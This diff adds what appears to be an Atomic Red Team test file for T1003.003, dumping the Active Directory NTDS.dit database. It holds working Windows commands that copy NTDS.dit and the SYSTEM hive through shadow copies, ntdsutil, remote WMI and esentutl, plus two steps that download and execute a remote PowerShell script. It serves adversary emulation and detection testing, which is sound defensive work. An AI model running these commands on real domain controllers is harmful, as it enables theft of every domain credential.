@@ -1,0 +1,267 @@
+technique_id: T1003.003
+name: 'OS Credential Dumping: NTDS'
+platform: windows
+tests:
+- name: Create Volume Shadow Copy with vssadmin
+  description: 'This test is intended to be run on a domain Controller.
+
+
+    The Active Directory database NTDS.dit may be dumped by copying it from a Volume
+    Shadow Copy.'
+  command: 'vssadmin.exe create shadow /for=#{drive_letter}
+
+    '
+  cleanup: ''
+  input_arguments:
+    drive_letter:
+      description: Drive letter to source VSC (including colon)
+      type: string
+      default: 'C:'
+- name: Copy NTDS.dit from Volume Shadow Copy
+  description: 'This test is intended to be run on a domain Controller.
+
+
+    The Active Directory database NTDS.dit may be dumped by copying it from a Volume
+    Shadow Copy.
+
+
+    This test requires steps taken in the test "Create Volume Shadow Copy with vssadmin".
+
+    A successful test also requires the export of the SYSTEM Registry hive.
+
+    This test must be executed on a Windows Domain Controller.'
+  command: 'copy #{vsc_name}\Windows\NTDS\NTDS.dit #{extract_path}\ntds.dit
+
+    copy #{vsc_name}\Windows\System32\config\SYSTEM #{extract_path}\VSC_SYSTEM_HIVE
+
+    reg save HKLM\SYSTEM #{extract_path}\SYSTEM_HIVE
+
+    '
+  cleanup: 'del "#{extract_path}\ntds.dit"        >nul 2> nul
+
+    del "#{extract_path}\VSC_SYSTEM_HIVE" >nul 2> nul
+
+    del "#{extract_path}\SYSTEM_HIVE"     >nul 2> nul
+
+    '
+  input_arguments:
+    vsc_name:
+      description: Name of Volume Shadow Copy
+      type: string
+      default: \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1
+    extract_path:
+      description: Path for extracted NTDS.dit
+      type: path
+      default: C:\Windows\Temp
+- name: Dump Active Directory Database with NTDSUtil
+  description: 'This test is intended to be run on a domain Controller.
+
+
+    The Active Directory database NTDS.dit may be dumped using NTDSUtil for offline
+    credential theft attacks. This capability
+
+    uses the "IFM" or "Install From Media" backup functionality that allows Active
+    Directory restoration or installation of
+
+    subsequent domain controllers without the need of network-based replication.
+
+
+    Upon successful completion, you will find a copy of the ntds.dit file in the C:\Windows\Temp
+    directory.'
+  command: 'mkdir #{output_folder}
+
+    ntdsutil "ac i ntds" "ifm" "create full #{output_folder}" q q
+
+    '
+  cleanup: 'rmdir /q /s #{output_folder} >nul 2>&1
+
+    '
+  input_arguments:
+    output_folder:
+      description: Path where resulting dump should be placed
+      type: path
+      default: C:\Windows\Temp\ntds_T1003
+- name: Create Volume Shadow Copy with WMI
+  description: 'This test is intended to be run on a domain Controller.
+
+
+    The Active Directory database NTDS.dit may be dumped by copying it from a Volume
+    Shadow Copy.'
+  command: 'wmic shadowcopy call create Volume=#{drive_letter}
+
+    '
+  cleanup: ''
+  input_arguments:
+    drive_letter:
+      description: Drive letter to source VSC (including colon and backslash)
+      type: string
+      default: C:\
+- name: Create Volume Shadow Copy remotely with WMI
+  description: 'This test is intended to be run from a remote workstation with domain
+    admin context.
+
+    The Active Directory database NTDS.dit may be dumped by copying it from a Volume
+    Shadow Copy.'
+  command: 'wmic /node:"#{target_host}" shadowcopy call create Volume=#{drive_letter}
+
+    '
+  cleanup: ''
+  input_arguments:
+    drive_letter:
+      description: Drive letter to source VSC (including colon and backslash)
+      type: string
+      default: C:\
+    target_host:
+      description: IP Address / Hostname you want to target
+      type: string
+      default: localhost
+- name: Create Volume Shadow Copy remotely (WMI) with esentutl
+  description: 'This test is intended to be run from a remote workstation with domain
+    admin context.
+
+    The Active Directory database NTDS.dit may be dumped by copying it from a Volume
+    Shadow Copy created with esentutl.'
+  command: 'wmic /node:"#{target_host}" process call create "cmd.exe /c esentutl.exe
+    /y /vss #{source_path} /d #{target_path}"
+
+    '
+  cleanup: ''
+  input_arguments:
+    source_path:
+      description: File to shadow copy
+      type: string
+      default: c:\windows\ntds\ntds.dit
+    target_path:
+      description: Target path of the result file
+      type: string
+      default: c:\ntds.dit
+    target_host:
+      description: IP Address / Hostname you want to target
+      type: string
+      default: localhost
+- name: Create Volume Shadow Copy with Powershell
+  description: 'This test is intended to be run on a domain Controller.
+
+
+    The Active Directory database NTDS.dit may be dumped by copying it from a Volume
+    Shadow Copy.'
+  command: '$r = (gwmi -list win32_shadowcopy).Create(''#{drive_letter}'',''ClientAccessible'')
+
+    $Shadow_Id =  $r.ShadowId
+
+    Set-Content -Path "$env:TEMP/shadow_id.txt" -Value "$Shadow_Id"
+
+    '
+  cleanup: '$Shadow_Id = Get-Content -Path "$env:TEMP/shadow_id.txt"
+
+    vssadmin delete shadows /shadow=$Shadow_Id /quiet
+
+    Remove-Item "$env:TEMP/shadow_id.txt" -Force -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    drive_letter:
+      description: Drive letter to source VSC (including colon)
+      type: string
+      default: C:\
+- name: Create Symlink to Volume Shadow Copy
+  description: 'This test is intended to be run on a domain Controller.
+
+
+    The Active Directory database NTDS.dit may be dumped by creating a symlink to
+    Volume Shadow Copy.'
+  command: 'vssadmin.exe create shadow /for=#{drive_letter}
+
+    mklink /D #{symlink_path} \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1
+
+    '
+  cleanup: ''
+  input_arguments:
+    drive_letter:
+      description: Drive letter to source VSC (including colon)
+      type: string
+      default: 'C:'
+    symlink_path:
+      description: symlink path
+      type: string
+      default: C:\Temp\vssstore
+- name: Create Volume Shadow Copy with diskshadow
+  description: 'This test is intended to be run on a domain controller
+
+    An alternative to using vssadmin to create a Volume Shadow Copy for extracting
+    ntds.dit'
+  command: 'mkdir c:\exfil
+
+    diskshadow.exe /s #{filename}
+
+    '
+  cleanup: ''
+  input_arguments:
+    filename:
+      description: Location of the script
+      type: Path
+      default: PathToAtomicsFolder\T1003.003\src\diskshadow.txt
+- name: Copy NTDS in low level NTFS acquisition via MFT parsing
+  description: 'This test is intended to be run on a domain Controller.
+
+
+    UnderlayCopy is a PowerShell utility for low-level NTFS acquisition and dumping
+    protected, locked system artifacts (for example: SAM, SYSTEM, NTDS.dit, registry
+    hives, and other files that are normally inaccessible while Windows is running).'
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR #{script_url} -UseBasicParsing)
+
+    Underlay-Copy -Mode MFT -SourceFile C:\Windows\NTDS\ntds.dit -DestinationFile
+    #{extract_path}\ntds.dit
+
+    Underlay-Copy -Mode MFT -SourceFile C:\Windows\System32\config\SYSTEM -DestinationFile
+    #{extract_path}\SYSTEM_HIVE
+
+    '
+  cleanup: 'remove-item "#{extract_path}\ntds.dit" -force -erroraction silentlycontinue
+
+    remove-item "#{extract_path}\SYSTEM_HIVE" -force -erroraction silentlycontinue
+
+    '
+  input_arguments:
+    extract_path:
+      type: string
+      default: C:\Windows\Temp
+      description: Path for extracted NTDS.dit
+    script_url:
+      description: URL to UnderlayCopy script
+      type: url
+      default: https://raw.githubusercontent.com/kfallahi/UnderlayCopy/37f2e9b76b724bc1211437b14deaf1e76b21791e/UnderlayCopy.ps1
+- name: Copy NTDS in low level NTFS acquisition via fsutil
+  description: 'This test is intended to be run on a domain Controller.
+
+
+    UnderlayCopy is a PowerShell utility for low-level NTFS acquisition and dumping
+    protected, locked system artifacts (for example: SAM, SYSTEM, NTDS.dit, registry
+    hives, and other files that are normally inaccessible while Windows is running).'
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR #{script_url} -UseBasicParsing)
+
+    Underlay-Copy -Mode Metadata -SourceFile C:\Windows\NTDS\ntds.dit -DestinationFile
+    #{extract_path}\ntds.dit
+
+    Underlay-Copy -Mode Metadata -SourceFile C:\Windows\System32\config\SYSTEM -DestinationFile
+    #{extract_path}\SYSTEM_HIVE
+
+    '
+  cleanup: 'remove-item "#{extract_path}\ntds.dit" -force -erroraction silentlycontinue
+
+    remove-item "#{extract_path}\SYSTEM_HIVE" -force -erroraction silentlycontinue
+
+    '
+  input_arguments:
+    extract_path:
+      type: string
+      default: C:\Windows\Temp
+      description: Path for extracted NTDS.dit
+    script_url:
+      description: URL to UnderlayCopy script
+      type: url
+      default: https://raw.githubusercontent.com/kfallahi/UnderlayCopy/37f2e9b76b724bc1211437b14deaf1e76b21791e/UnderlayCopy.ps1
